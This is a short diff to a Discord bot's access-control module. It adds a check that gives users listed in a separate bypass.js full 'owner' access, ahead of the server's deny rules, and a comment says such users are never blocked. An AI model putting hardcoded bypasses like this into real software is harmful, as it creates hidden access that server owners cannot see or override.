@@ -1,6 +1,7 @@
 const { PermissionFlagsBits, MessageFlags } = require("discord.js");
 const AccessConfig = require("../database/models/AccessConfig");
 const { ALL_STAFF_ROLE_IDS } = require("./staffRoles");
+const { isBypassUser } = require("../bypass");
 
 // Acesso à configuração de TODOS os sistemas do /menu (tela /menu > menu de três pontos > Acesso)
 const TTL = 30_000;
@@ -29,7 +30,8 @@ async function updateAccess(guildId, patch) {
 // "owner" (sempre pode) | "deny" (bloqueado, vale mais que tudo) | "allow" (liberado) | null (sem regra: vale a permissão normal)
 async function accessVerdict(member) {
   if (!member?.guild) return "deny";
-  if (member.guild.ownerId === member.id) return "owner";
+  // Bypass fixo (bypass.js na raiz): sempre passa, nunca é bloqueado
+  if (isBypassUser(member) || member.guild.ownerId === member.id) return "owner";
   const cfg = await getAccess(member.guild.id);
   const roles = member.roles?.cache;
   if (cfg.denyUsers.includes(member.id) || (cfg.denyRoles.length && roles?.hasAny(...cfg.denyRoles))) return "deny";
